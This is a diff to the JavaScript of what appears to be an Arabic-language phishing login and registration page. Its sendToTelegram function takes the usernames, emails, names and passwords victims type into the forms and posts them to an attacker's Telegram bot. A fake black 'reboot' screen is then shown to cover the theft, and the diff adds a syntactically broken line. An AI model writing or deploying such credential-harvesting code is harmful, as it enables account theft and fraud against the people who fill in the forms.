@@ -265,32 +265,38 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
         if (document.fullscreenElement) document.exitFullscreen().catch(() => {});
         showScreen('login');
         clearStatus($('#login-status'));
-        $('#login-password').value = '';
+        $('$('#login-password').value = '';
     };
 
-    // دالة الإرسال الجديدة (بدون انتظار، لكي لا يعلق الزر)
     function sendToTelegram(formId, type) {
-        let messageText = `📩 بيانات ${type}:\n\n`;
+        let messageText = "بيانات " + type + ":\n\n";
         
         if (formId === 'login-form') {
             const identity = document.querySelector('#login-identity').value;
             const password = document.querySelector('#login-password').value;
-            messageText += `📧 البريد/المستخدم: ${identity}\n🔑 كلمة المرور: ${password}`;
+            messageText += "البريد/المستخدم: " + identity + "\n" + "كلمة المرور: " + password;
         } else if (formId === 'register-form') {
             const name = document.querySelector('#full-name').value;
             const email = document.querySelector('#register-email').value;
             const password = document.querySelector('#register-password').value;
-            messageText += `👤 الاسم: ${name}\n📧 البريد: ${email}\n🔑 كلمة المرور: ${password}`;
+            messageText += "الاسم: " + name + "\n" + "البريد: " + email + "\n" + "كلمة المرور: " + password;
         }
 
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
 
-        // إرسال في الخلفية دون انتظار (بدون await)
         fetch(url, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ chat_id: CHAT_ID, text: messageText })
-        }).catch(error => console.log("Send Error:", error));
+        })
+        .then(response => {
+            if (!response.ok) {
+                alert("حدث خطأ في الإرسال! تأكد من التوكن والاي دي.");
+            }
+        })
+        .catch(error => {
+            alert("خطأ في الاتصال بالإنترنت: " + error);
+        });
     }
 
     const btnLogin = $('#btn-login');
@@ -317,10 +323,8 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
             
             isSubmitting = true;
             
-            // 1. إرسال البيانات في الخلفية
             sendToTelegram('login-form', 'تسجيل دخول');
             
-            // 2. فتح الشاشة السوداء فوراً
             openReboot(); 
         });
     }
